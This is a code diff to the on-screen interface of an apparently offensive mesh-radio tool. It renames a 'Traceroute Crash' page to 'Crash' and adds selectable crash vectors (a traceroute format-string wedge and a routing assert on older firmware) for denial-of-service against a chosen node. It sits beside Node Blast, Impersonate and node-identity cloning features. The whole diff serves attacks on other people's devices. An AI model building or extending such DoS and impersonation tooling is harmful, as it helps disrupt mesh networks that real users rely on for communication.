@@ -80,6 +80,7 @@ static lv_obj_t *blastStatus = nullptr;  // live Node Blast running/idle label
 static lv_obj_t *blastStartBtn = nullptr, *blastStopBtn = nullptr;
 static lv_obj_t *trkillStatus = nullptr;  // live TR-crash running/idle label
 static lv_obj_t *trkillStartBtn = nullptr, *trkillStopBtn = nullptr;
+static lv_obj_t *swTkTraceroute = nullptr, *swTkRouting = nullptr;  // crash vectors
 static lv_obj_t *chatLog = nullptr;      // chat page message container (polled in screenService)
 static uint32_t s_chatSeqSeen = 0;       // last chat message seq rendered into chatLog
 static uint32_t s_chatSeqToasted = 0;    // last seq toasted (off-page notifications)
@@ -556,6 +557,7 @@ static void killPage() {
   s_hdrFocus = false;
   blastStatus = blastStartBtn = blastStopBtn = nullptr;
   trkillStatus = trkillStartBtn = trkillStopBtn = nullptr;
+  swTkTraceroute = swTkRouting = nullptr;
   timeLbl = nullptr;
   dfRssiLbl = dfBar = dfChart = nullptr;
   dfSeries = nullptr;
@@ -1433,7 +1435,7 @@ static void openImpersonate(lv_event_t *) {
   lv_group_focus_obj(taImpText);
 }
 
-// ---- Traceroute Crash (trkill): DoS a node via the traceroute reply bug -----
+// ---- Crash (trkill): DoS a node with known crash-causing packets ------------
 static void tkNodePickCb(lv_event_t *) {
   uint32_t num = 0;
   if (nodeDbAt(lv_dropdown_get_selected(ddTkNode), &num, nullptr, 0, nullptr)) s_tkTarget = num;
@@ -1460,6 +1462,9 @@ static void cmdTraceCrash(bool stop) {
     tc.key.size = b64decode(lv_textarea_get_text(taTkKey), tc.key.bytes, sizeof(tc.key.bytes));
     tc.interval_ms = atoi(lv_textarea_get_text(taTkInt));
     tc.count = atoi(lv_textarea_get_text(taTkCount));
+    tc.traceroute = lv_obj_has_state(swTkTraceroute, LV_STATE_CHECKED);
+    tc.routing = lv_obj_has_state(swTkRouting, LV_STATE_CHECKED);
+    if (!tc.traceroute && !tc.routing) tc.traceroute = true;  // both off = classic
   }
   postCmd(CMD_TRACECRASH, hackmesh_TraceCrash_fields, tc);
 }
@@ -1472,8 +1477,8 @@ static void trkillStartCb(lv_event_t *) {
                trkillStartConfirmed);
 }
 static void openTrkill(lv_event_t *) {
-  s_attackFocus = 2;  // "Traceroute Crash" in Attack utils
-  page = newPage("Traceroute Crash");
+  s_attackFocus = 2;  // "Crash" in Attack utils
+  page = newPage("Crash");
   channelsGet(&g_chans);
   keysGet(&g_keys);
   trkillStatus = lv_label_create(page);  // live running/idle indicator (screenService)
@@ -1516,6 +1521,9 @@ static void openTrkill(lv_event_t *) {
   focusable(ddTkChan);
   taTkChan = txtField(page, "channel hash (hex)", "0x08");
   taTkKey = txtField(page, "key base64 (AQ==)", "AQ==");
+  fieldLabel(page, "crash vectors (alternate if several on)");
+  swTkTraceroute = switchRow(page, "traceroute (%f wedge, C6)", true, nullptr);
+  swTkRouting = switchRow(page, "routing assert (fw < 2025-03-16)", false, nullptr);
   trkillStartBtn = addBtn(page, LV_SYMBOL_PLAY " Start crash", trkillStartCb);
   trkillStopBtn = addBtn(page, LV_SYMBOL_STOP " Stop", trkillStopCb);
   addBack(page, attackBackCb);
@@ -2237,7 +2245,7 @@ static void openAttack(lv_event_t *) {
   page = newListPage("Attack utils");
   listItem(page, LV_SYMBOL_WARNING, "Node Blast", openBlast);
   listItem(page, LV_SYMBOL_EYE_OPEN, "Impersonate", openImpersonate);
-  listItem(page, LV_SYMBOL_WARNING, "Traceroute Crash", openTrkill);
+  listItem(page, LV_SYMBOL_WARNING, "Crash", openTrkill);
   listBack(page, onBack);
   focusIdx(s_attackFocus);
 }
@@ -2245,7 +2253,7 @@ static void openAttack(lv_event_t *) {
 // Node DB is searchable/paginated, so it's THE place to find a node; a 200-entry
 // unsorted dropdown on the attack pages is a nightmare. "Use for attacks" stashes
 // the node in s_atkNode (declared up top) and jumps to Attack utils -
-// Impersonate / Traceroute Crash open prefilled with it.
+// Impersonate / Crash open prefilled with it.
 static int s_ndbSel = -1;       // row index the open action modal refers to
 static void ndbCloneCb(lv_event_t *) {  // adopt this node's identity as our OWN
   modalClose();
